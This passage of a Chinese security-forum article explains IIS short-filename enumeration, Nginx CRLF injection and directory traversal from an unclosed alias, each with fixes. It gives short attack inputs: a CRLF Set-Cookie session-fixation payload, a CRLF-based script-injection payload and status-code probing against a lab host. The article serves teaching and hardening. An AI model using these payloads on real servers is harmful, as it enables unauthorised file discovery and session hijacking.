+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204224571f1ffe5dd5608e7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204224571f1ffe5dd5608e7.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>原理</p>
+<p>由于短文件名的长度固定（xxxxxx~xxxx），因此黑客可直接对短文件名进行暴力破解 ，从而访问对应的文件。</p>
+<p>我们可以在启用.net的IIS下暴力列举短文件名，原因是：</p>
+<p>访问存在的短文件名，返回404</p>
+<p>访问不存在的短文件名，返回400</p>
+<p>危害</p>
+<p>猜解后台地址</p>
+<p>猜解敏感文件，例如备份的 rar、zip、.bak、.SQL文件等</p>
+<p>在某些情形下，甚至可以通过短文件名web直接下载对应的文件。比如下载备份SQL文件</p>
+<p>局限性</p>
+<p>只能猜解前六位，以及扩展名的前3位；</p>
+<p>名称较短的文件是没有相应的短文件名的；</p>
+<p>需要IIS和.net两个条件都满足。</p>
+<p>版本</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422456b6b528f2eb880e4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422456b6b528f2eb880e4.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>利用方法</p>
+<pre><code class="language-javascript">dir /x</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042245f629c9e2c6843842.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042245f629c9e2c6843842.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>在外部访问，文件存在则显示404，不存在则显示400</p>
+<p>访问[url]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.t00ls.com" target="_blank">http://10.10.10.136/A</a>[/url]/a.aspx，存在，返回状态码404</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422451d1ba72dc40952e2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422451d1ba72dc40952e2.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>访问[url]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.t00ls.com" target="_blank">http://10.10.10.136/B</a>[/url]/a.aspx，不存在，返回状态码400</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422446e5d22a917a5342f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422446e5d22a917a5342f.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204224475d2efe5689d28d6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204224475d2efe5689d28d6.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>访问[url]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.t00ls.com" target="_blank">http://10.10.10.136/AA</a>[/url]/a.aspx</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422447dc10c3628ca2ab8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422447dc10c3628ca2ab8.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>就这样猜解下去，可以实现暴力猜解后台地址等，也可以利用脚本进行猜解。</p>
+<p>修复方法
+方法一：</p>
+<p>升级.net framework；
+方法二：</p>
+<p>修改注册列表</p>
+<pre><code class="language-javascript">HKLM_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\FileSystem\NtfsDisable8dot3NameCreation的值为1；</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422449c93bf04078d937a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422449c93bf04078d937a.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>将Web文件夹复制到另一个新路径备份，将原来的文件夹删除，再将备份文件移动到原来路径下。</p>
+<p>再次访问</p>
+<p>[url]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.t00ls.com" target="_blank">http://10.10.10.136/A</a>[/url]/a.aspx</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422430b25ca5d50aea723.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422430b25ca5d50aea723.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>[url]<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.t00ls.com" target="_blank">http://10.10.10.136/B</a>[/url]/a.aspx</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042243334409540326ff92.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042243334409540326ff92.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>备注
+如果你的web环境不需要asp.net的支持你可以进入Internet 信息服务(IIS)管理器 --- Web 服务扩展 - ASP.NET 选择禁止此功能。</p>
+<p><strong>Nginx</strong></p>
+<p>Nginx配置错误</p>
+<p>CRLF</p>
+<p>CRLF回车+换行(\r\n)的简称；</p>
+<p>HTTP Header与HTTP Body是用两个CRLF分隔的，浏览器根据两个CRLF来取出HTTP内容并且显示出来通过控制HTTP消息头中的字符，注入一些恶意的换行，就能注入一些会话或者HTML代码比如就可以实现会话固定等等</p>
+<p>漏洞成因</p>
+<p>CRLF会话固定</p>
+<p>通过控制HTTP消息头中的字符，注入一些恶意的换行，就能注入一些会话或者HTML代码，并且使用了解码的URI跳转</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042243451cec003104f015.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042243451cec003104f015.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>构造请求头</p>
+<pre><code class="language-javascript">%0a%0dSet-Cookie:JSPSESSIONID%3D360</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042242999d1a1f4402f3c0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042242999d1a1f4402f3c0.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>CRLF注入导致的反射型XSS
+​   使用了解码的uri跳转</p>
+<pre><code class="language-javascript">$uri：解码后请求路径，不含参数；
+$document_uri：解码后请求路径，不含参数；
+$request_uri：完整的URI，不解码</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042242d02ad440ba88318d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042242d02ad440ba88318d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<pre><code class="language-javascript">%0d%0a%0d%0a&lt;script&gt;alert(2)&lt;/script&gt;</code></pre>
+<p>配置不当导致目录穿越</p>
+<p>Nginx开启了反向代理，静态文件存储在/home/文件下，访问时在url中输入files即可访问</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204224227528f1eacb49dae.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204224227528f1eacb49dae.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>但是，files没有用/闭合，导致在url后加 ../等也可以被执行，从而导致了目录穿越</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204224265acb1e42d67b1c5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204224265acb1e42d67b1c5.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>环境搭建</p>
+<pre><code class="language-javascript">docker-compose up -d</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042240fe0b63d0f19e2830.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042240fe0b63d0f19e2830.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>利用方法</p>
+<p>目录穿越</p>
+<p>正常访问</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204224077c4fa9351ae4d47.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204224077c4fa9351ae4d47.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>构造url，实现了目录穿越</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204223954cfbd6d80fdb308.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204223954cfbd6d80fdb308.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>修复方法</p>
+<p>CRLF</p>
+<p>修改配置文件，使用不解码的uri跳转</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/1812042239e2a7433bffade331.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/1812042239e2a7433bffade331.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>修复效果</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/181204223945f05e71a501d178.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/181204223945f05e71a501d178.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>目录穿越</p>
+<p>在配置里，将files用/闭合</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422396bd774a407ad3b90.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422396bd774a407ad3b90.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>修复结果</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1812/18120422390070b4553aab8b21.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1812/18120422390070b4553aab8b21.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>备注</p>
+<p>URL编码</p>
+<p>%0a 换行符</p>
+<p>%0d 回车符</p>
+<p>%3d =</p>
+<p>整理这么多手都麻了，目前总结的就这么多了，若有错误请各位大佬多多指教！</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/26/18_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12618.html"><span>yifan101</span></a><span class="posts">2篇文章</span><span class="posts">41篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"><strong>一凡人，亦凡人</strong></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
